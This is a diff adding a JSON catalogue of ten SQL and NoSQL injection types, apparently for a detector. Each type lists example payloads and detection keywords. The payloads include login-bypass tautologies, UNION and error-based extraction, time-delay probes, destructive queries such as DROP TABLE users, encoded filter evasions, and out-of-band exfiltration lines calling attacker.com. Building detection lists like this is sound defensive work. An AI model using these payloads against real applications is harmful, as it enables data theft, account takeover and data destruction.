@@ -1,0 +1,137 @@
+{
+  "sql_injection_patterns": [
+    {
+      "id": 1,
+      "name": "UNION-Based Injection",
+      "category": "union",
+      "description": "Classic UNION-based probing to extract data",
+      "examples": [
+        "' UNION SELECT id,username,password FROM users WHERE id=1--",
+        "' UNION SELECT id,username,password FROM users WHERE id=1 AND 1=1--",
+        "' UNION SELECT id,username,password FROM users WHERE id=1 AND 1=2--",
+        "' UNION SELECT NULL,NULL,NULL--",
+        "' UNION SELECT 1,2,3--"
+      ],
+      "detection_keywords": ["UNION", "SELECT", "FROM", "WHERE"]
+    },
+    {
+      "id": 2,
+      "name": "Boolean-Based Blind Injection",
+      "category": "boolean",
+      "description": "Using boolean conditions to infer data",
+      "examples": [
+        "' OR '1'='1",
+        "' OR '1'='1'--",
+        "' OR '1'='1'/*",
+        "' OR '1'='1'#",
+        "admin'--",
+        "admin'/*",
+        "admin'#",
+        "' OR 1=1--",
+        "' OR 'a'='a"
+      ],
+      "detection_keywords": ["OR", "1=1", "'1'='1", "--", "/*", "#"]
+    },
+    {
+      "id": 3,
+      "name": "Time-Based Blind Injection",
+      "category": "time",
+      "description": "Using time delays to infer data",
+      "examples": [
+        "'; WAITFOR DELAY '00:00:05'--",
+        "'; SELECT SLEEP(5)--",
+        "'; pg_sleep(5)--",
+        "'; BENCHMARK(5000000,MD5(1))--",
+        "'; (SELECT * FROM (SELECT(SLEEP(5)))a)--"
+      ],
+      "detection_keywords": ["SLEEP", "WAITFOR", "DELAY", "BENCHMARK", "pg_sleep"]
+    },
+    {
+      "id": 4,
+      "name": "Error-Based Injection",
+      "category": "error",
+      "description": "Exploiting database errors to extract information",
+      "examples": [
+        "' AND (SELECT * FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+        "' AND extractvalue(rand(),concat(0x3a,version()))--",
+        "' AND updatexml(rand(),concat(0x3a,version()),0)--",
+        "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--"
+      ],
+      "detection_keywords": ["extractvalue", "updatexml", "CONCAT", "FLOOR", "RAND"]
+    },
+    {
+      "id": 5,
+      "name": "Stacked Queries",
+      "category": "stacked",
+      "description": "Multiple SQL statements executed sequentially",
+      "examples": [
+        "'; DROP TABLE users;--",
+        "'; INSERT INTO users VALUES ('hacker','password');--",
+        "'; DELETE FROM users WHERE id=1;--",
+        "'; UPDATE users SET password='hacked' WHERE username='admin';--"
+      ],
+      "detection_keywords": [";", "DROP", "INSERT", "DELETE", "UPDATE"]
+    },
+    {
+      "id": 6,
+      "name": "Out-of-Band Injection",
+      "category": "oob",
+      "description": "Using external channels to extract data",
+      "examples": [
+        "'; EXEC xp_cmdshell('nslookup attacker.com');--",
+        "'; SELECT LOAD_FILE(CONCAT('\\\\',(SELECT version()),'.attacker.com\\a.txt'));--",
+        "'; SELECT * FROM users INTO OUTFILE '/tmp/users.txt';--"
+      ],
+      "detection_keywords": ["xp_cmdshell", "LOAD_FILE", "INTO OUTFILE", "nslookup"]
+    },
+    {
+      "id": 7,
+      "name": "Second-Order Injection",
+      "category": "second_order",
+      "description": "Stored data that is later used in SQL queries",
+      "examples": [
+        "admin'; UPDATE users SET password='hacked' WHERE username='admin';--",
+        "user'; INSERT INTO logs VALUES ('admin', 'password123');--"
+      ],
+      "detection_keywords": ["UPDATE", "INSERT", "stored"]
+    },
+    {
+      "id": 8,
+      "name": "NoSQL Injection",
+      "category": "nosql",
+      "description": "Injection attacks against NoSQL databases",
+      "examples": [
+        "{\"$where\": \"this.username == 'admin' && this.password == 'admin' || '1'=='1'\"}",
+        "{\"username\": {\"$ne\": null}, \"password\": {\"$ne\": null}}",
+        "{\"username\": {\"$regex\": \".*\"}, \"password\": {\"$regex\": \".*\"}}"
+      ],
+      "detection_keywords": ["$where", "$ne", "$regex", "$gt", "$lt"]
+    },
+    {
+      "id": 9,
+      "name": "Comment-Based Bypass",
+      "category": "comment",
+      "description": "Using SQL comments to bypass filters",
+      "examples": [
+        "'/**/OR/**/1=1--",
+        "'/**/UNION/**/SELECT/**/NULL--",
+        "'/*comment*/OR/*comment*/1=1--",
+        "'/**/UNION/**/ALL/**/SELECT/**/NULL--"
+      ],
+      "detection_keywords": ["/**/", "/*", "*/", "comment"]
+    },
+    {
+      "id": 10,
+      "name": "Encoding-Based Bypass",
+      "category": "encoding",
+      "description": "Using various encodings to bypass filters",
+      "examples": [
+        "%27%20OR%20%271%27%3D%271",
+        "CHAR(39)+CHAR(32)+CHAR(79)+CHAR(82)+CHAR(32)+CHAR(39)+CHAR(49)+CHAR(39)+CHAR(61)+CHAR(39)+CHAR(49)",
+        "0x27204F52202731273D2731",
+        "'%20OR%20'1'='1"
+      ],
+      "detection_keywords": ["CHAR(", "0x", "%27", "%20", "URL encoding"]
+    }
+  ]
+}
